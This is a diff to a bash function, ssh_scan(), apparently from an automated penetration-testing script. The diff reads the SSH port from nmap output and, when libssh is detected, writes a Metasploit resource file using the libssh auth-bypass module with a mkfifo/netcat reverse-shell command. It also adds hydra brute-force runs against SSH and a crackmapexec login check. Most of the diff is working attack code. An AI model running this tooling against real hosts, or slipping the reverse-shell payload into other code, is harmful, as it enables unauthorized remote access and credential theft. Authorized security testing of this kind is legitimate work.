@@ -263,66 +263,86 @@ ssh_scan()
   local target="${1:-}"
   # XML with services from previous scans result
   local services_xml="$FOLDER_ROOT/scans/nmap/services_scan.xml"
-  # FTP port, script output, and loot directory
+  # SSH port
   local port
 
-  if grep -q 'libssh' "$xml"; then
+  # Get SSH port from the service scan
+  port=$(xmllint --xpath '//port[state/@state="open"][service/@name="ssh"]/@portid' "$services_xml" 2>/dev/null \
+          | grep -oP '\d+' || true)
+
+  if [[ -z $port ]]; then
+    echo -e "${RED}[*]${NC} No SSH service detected."
+    return 0
+  fi
+
+  if grep -q 'libssh' "$services_xml"; then
     echo -e "${CYAN}[*]${NC} libssh detected."
 
     # Get target ip for exploit
-    local _target_ip
-    _target_ip="$(dig +short $target | tail -n1)"
+    local _target_ip="$target"
 
     # Get target ip network interface
     local _iface
-    _iface="$(ip route get $_target_ip 2>/dev/null \
+    _iface="$(ip route get "$_target_ip" 2>/dev/null \
       | awk '{for(i=1;i<=NF;i++) if ($i=="dev") print $(i+1)}')"
 
     # Get lhost for metasploit reverse shell
     local _lhost
-    _lhost="$(ip -4 addr show $iface | awk '/inet /{print $2}' | cut -d/ -f1)"
+    _lhost="$(ip -4 addr show "$_iface" | awk '/inet /{print $2}' | cut -d/ -f1)"
 
-    # Create rev shell exploit with nmap
+    # Create rev shell exploit resource file for metasploit
     local _rev_shell_exploit="/tmp/libssh_rev_shell"
-    cat > "$_rev_shell" <<EOF
+    cat > "$_rev_shell_exploit" <<EOF
 use scanner/ssh/libssh_auth_bypass
 set RHOSTS $_target_ip
-set RPORT $_port
+set RPORT $port
 set ACTION EXECUTE
 set CMD 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc $_lhost 9001 >/tmp/f'
 set LHOST $_lhost
 run
 EOF
-    echo -e "${YELLOW}[*]${NC} Run the following command with a netcat listener on port 9001: msfconsole -q -r _rev_shell_exploit"
+
+    echo -e "${YELLOW}[*]${NC} Run the following command with a netcat listener on port 9001: msfconsole -q -r $_rev_shell_exploit"
+  fi
 
   if (( BRUTE_FORCE )); then
     echo -e "${CYAN}[*]${NC} Bruteforce mode was selected."
+
     if [[ -z $CREDS ]]; then
       echo -e "${CYAN}[*]${NC} Initiating bruteforce without credentials."
-      # hydra command
+      hydra -L /usr/share/metasploit-framework/data/wordlists/unix_users.txt \
+            -P /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt \
+            "ssh://${target}:${port}"
+
     elif [[ $CREDS != *:* ]]; then
       local user=$CREDS
       echo -e "${YELLOW}[*]${NC} Username known ($user), cracking password..." >&2
-      # Hydra command
+      hydra -l "$user" \
+            -P /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt \
+            "ssh://${target}:${port}"
 
     else
       local user=${CREDS%%:*}
-      local pass=${CREDS#:*}
+      local pass=${CREDS#*:}
 
       if [[ -z $user && -z $pass ]]; then
         echo -e "${RED}[-]${NC} --creds is empty on both sides of ':'" >&2
         return 1
       elif [[ -z $user ]]; then
         echo -e "${YELLOW}[*]${NC} Password known, cracking username..." >&2
-        hydra -L /usr/share/metasploit-framework/data/wordlists/unix_users.txt -p $pass ftp://$target:$port
+        hydra -L /usr/share/metasploit-framework/data/wordlists/unix_users.txt \
+              -p "$pass" \
+              "ssh://${target}:${port}"
       elif [[ -z $pass ]]; then
         echo -e "${YELLOW}[*]${NC} Username known ($user), cracking password..." >&2
-        hydra -l $user -P /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt ftp://$target:$port
+        hydra -l "$user" \
+              -P /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt \
+              "ssh://${target}:${port}"
       else
         echo -e "${GREEN}[*]${NC} Full credentials: $user:$pass" >&2
-        output=$(crackmapexec ftp $target -u $user -p $pass)
+        output=$(crackmapexec ssh "$target" -u "$user" -p "$pass" --port "$port" 2>&1)
         if [[ $output == *"[+]"* ]]; then
-          echo -e "${GREEN}[*]${NC} Valid FTP credentials found: $user:$pass"
+          echo -e "${GREEN}[*]${NC} Valid SSH credentials found: $user:$pass"
           return 0
         else
           echo -e "${RED}[*]${NC} Invalid credentials: $user:$pass"
